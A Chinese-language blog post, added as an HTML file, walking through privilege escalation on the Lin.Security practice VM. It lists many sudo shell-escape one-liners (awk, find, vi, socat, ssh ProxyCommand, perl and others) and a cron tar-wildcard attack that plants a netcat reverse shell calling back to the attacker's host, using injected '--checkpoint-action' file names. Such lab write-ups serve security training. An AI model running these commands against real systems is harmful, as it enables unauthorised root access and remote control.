@@ -1,0 +1,237 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Lin.Security靶机渗透 - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>Lin.Security靶机渗透</h1><div class="meta">2022-06-01<span class="tag">靶机</span><span class="tag">linux</span></div><h1>Lin.Security靶机渗透</h1>
+<p>使用以下凭据登录主机账号密码：bob / secret</p>
+<p>下载地址：https://in.security/downloads/lin.security_v1.0.ova</p>
+<h2>环境配置</h2>
+<p>开机的一瞬间，按shift，然后按e，就会进入命令行，如下图，修改<code>rw signie init=/bin/bash</code>,中间的Maybe-ubiquity是原本就有的, 碰到一个博主修改错误的配置方法，搞我心态！！！</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>按ctrl+x或者F10重启，重启之后查看网卡为<code>ens33</code></p>
+<p><strong>ifconfig -a</strong></p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<pre><code>vim /etc/netplan/50-cloud-init.yaml
+netplan apply //配置应用生效
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>重启</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<h2>信息收集</h2>
+<p>1.namp扫描</p>
+<pre><code>nmap -sS -sV -T4 -p- 192.168.134.137
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<pre><code>ssh bob@192.168.134.137
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<h2>sudo提权</h2>
+<ol>
+<li>sudo -l 查看支持root权限的命令</li>
+</ol>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>~~~~bash
+   /bin/ash, /usr/bin/awk, /bin/bash, /bin/sh, /bin/csh, /usr/bin/curl, /bin/dash, /bin/ed,
+           /usr/bin/env, /usr/bin/expect, /usr/bin/find, /usr/bin/ftp, /usr/bin/less, /usr/bin/man,
+           /bin/more, /usr/bin/scp, /usr/bin/socat, /usr/bin/ssh, /usr/bin/vi, /usr/bin/zsh,
+           /usr/bin/pico, /usr/bin/rvim, /usr/bin/perl, /usr/bin/tclsh, /usr/bin/git, /usr/bin/script,
+           /usr/bin/scp
+   ~~~~</p>
+<ol start="2">
+<li>socat权限</li>
+</ol>
+<ul>
+<li>
+<p>先建立一个1234的shell</p>
+<p>~~~
+ sudo socat tcp-listen:1234,reuseaddr,fork exec:sh,pty,stderr,setsid,sigint,sane
+ ~~~</p>
+<p><p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p></p>
+</li>
+<li>
+<p>新建一个远程连接，在启动本地1234的listen</p>
+<p>~~~
+ socat FILE:<code>tty</code>,raw,echo=0 TCP:127.0.0.1:1234
+ ~~~</p>
+<p><p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p></p>
+</li>
+</ul>
+<ol start="3">
+<li>awk权限</li>
+</ol>
+<p>~~~~
+   sudo awk 'BEGIN {system("/bin/sh")}'
+   ~~~~</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="4">
+<li>ed提权</li>
+</ol>
+<p>ed命令用于启动ed文本编辑器，使用ed命令访问空缓冲区来调用bash/sh shell造成提权。</p>
+<p>~~~
+   sudo ed
+   !sh
+   ~~~</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>这里有个问题，exit无法退出，需要使用w保存，q退出：</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="5">
+<li>find提权</li>
+</ol>
+<p>~~~~
+   sudo find . -exec /bin/sh \; -quit
+   ~~~~</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="6">
+<li>env环境变量提权</li>
+</ol>
+<p>~~~~text
+   应用程序使用了system等函数调用了系统命令，但是没有使用绝对路径而是使用env命令从环境变量中进行查找，这就可能通过修改环境变量来进行权限提升</p>
+<p>sudo sh -c 'cp $(which env) .; chmod +s ./env'
+   ./env /bin/sh -p
+   ~~~~</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="7">
+<li>less、more、man提权</li>
+</ol>
+<p>~~~
+   sudo less /etc/passwd
+   !/bin/sh</p>
+<p>sudo more /etc/passwd
+   !/bin/sh</p>
+<p>Sudo man man</p>
+<p>!/bin/sh
+   ~~~</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="8">
+<li>expect提权</li>
+</ol>
+<p>expect是一个自动化交互套件，主要应用于执行命令和程序时，系统以交互形式要求输入指定字符串，实现交互通信。</p>
+<p><code>kotlin
+   sudo expect -c "spawn /bin/sh;interact"</code></p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<ol start="9">
+<li>scp提权</li>
+</ol>
+<p>~~~~
+   TF=$(mktemp)
+   echo 'sh 0&lt;&amp;2 1&gt;&amp;2' &gt; $TF
+   chmod +x "$TF"
+   sudo scp -S $TF x y:
+   ~~~~</p>
+<p>~~~
+   sudo pico
+   ^R^X
+   reset; sh 1&gt;&amp;0 2&gt;&amp;0
+   ~~~</p>
+<ol start="10">
+<li>
+<p>ssh提权</p>
+<p>~~~
+sudo ssh -o ProxyCommand=';sh 0&lt;&amp;2 1&gt;&amp;2' x
+~~~</p>
+</li>
+<li>
+<p>vi提权</p>
+<p>~~~
+sudo vi -c ':!/bin/sh' /dev/null
+~~~</p>
+</li>
+<li>
+<p>pico提权</p>
+<p>~~~
+sudo pico
+^R^X
+reset; sh 1&gt;&amp;0 2&gt;&amp;0
+~~~</p>
+<p>~~~~
+这个操作方法：在键盘上按住ctrl+r和ctrl+x然后执行下面的命令，执行完成之后再次按住ctrl+r和ctrl+x再输入要执行的命令，比如id，那么就会以root权限执行
+~~~~</p>
+</li>
+<li>
+<p>rvim提权</p>
+<p>~~~~
+sudo rvim -c ':python3 import os; os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+~~~~</p>
+</li>
+<li>
+<p>perl提权</p>
+<p>~~~
+sudo perl -e 'exec "/bin/sh";'s
+~~~</p>
+</li>
+<li>
+<p>tclsh提权</p>
+<p>~~~~
+sudo tclsh
+exec /bin/sh &lt;@stdin &gt;@stdout 2&gt;@stderrs
+~~~~</p>
+</li>
+<li>
+<p>git提权</p>
+<p>~~~~
+sudo git -p help config
+!/bin/sh
+~~~~</p>
+</li>
+<li>
+<p>script提权</p>
+<p>~~~
+sudo script -q /dev/null
+~~~</p>
+</li>
+</ol>
+<h2>密码信息收集提权</h2>
+<ol>
+<li>cat /etc/passwd,   类似root:x:0:0:root:/root:/bin/bash，在这种情况下，x表示该用户的密码哈希存储在/etc/shadow中</li>
+<li>尝试爆破</li>
+</ol>
+<h2><strong>taskset提权：</strong></h2>
+<pre><code class="language-python">taskset 1 /bin/bash -p
+</code></pre>
+<h2><strong>定时任务cron提权：</strong></h2>
+<p>查看定时任务<strong>cat /etc/crontab</strong></p>
+<p>1.在kali上生成反弹shell的payload：</p>
+<pre><code>msfvenom -p cmd/unix/reverse_netcat lhost=192.168.134.130 lport=1234 R
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>payload</p>
+<pre><code>mkfifo /tmp/wkee; nc 192.168.134.130 1234 0&lt;/tmp/wkee | /bin/sh &gt;/tmp/wkee 2&gt;&amp;1; rm /tmp/wkee
+</code></pre>
+<p>2.将payload写入到定时任务的sh文件中：</p>
+<pre><code>echo &quot;mkfifo /tmp/wkee; nc 192.168.134.130 1234 0&lt;/tmp/wkee | /bin/sh &gt;/tmp/wkee 2&gt;&amp;1; rm /tmp/wkee&quot; &gt; shell.sh &amp;&amp; chmod +x shell.sh
+echo &quot;&quot; &gt; &quot;–checkpoint-action=exec=sh shell.sh&quot;  //注入一个指定检查点动作的标志
+echo &quot;&quot; &gt; --checkpoint=1 //注入一个标志来指定我们的检查点
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p>3.打开另一个窗口，重新远程登陆，进行监听，成功反弹shell</p><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
